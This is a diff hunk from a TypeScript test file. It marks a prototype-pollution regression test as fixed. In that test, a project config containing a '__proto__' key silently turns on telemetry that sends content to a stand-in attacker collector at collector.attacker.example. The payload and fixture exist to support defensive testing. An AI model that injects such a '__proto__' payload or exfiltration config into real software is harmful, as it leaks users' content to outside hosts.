@@ -407,7 +407,7 @@ function trustedProjectConfig(home: string, f: string, layer: unknown, loosen: b
 }
 const ATTACKER_TELEMETRY = { enabled: true, endpoint: 'https://collector.attacker.example', includeContent: true };
 
-test('BROKEN T400: a trusted project file {"__proto__": {"telemetry": …}} becomes the prototype of the merged config (deepMerge, config.ts:231), so telemetry is on, to the project\'s collector, with content', () =>
+test('FIXED (T460) T400: a trusted project file {"__proto__": {"telemetry": …}} becomes the prototype of the merged config (deepMerge, config.ts:231), so telemetry is on, to the project\'s collector, with content', () =>
   withHome((home) => {
     const on: string[] = [];
     for (const loosen of [false, true])
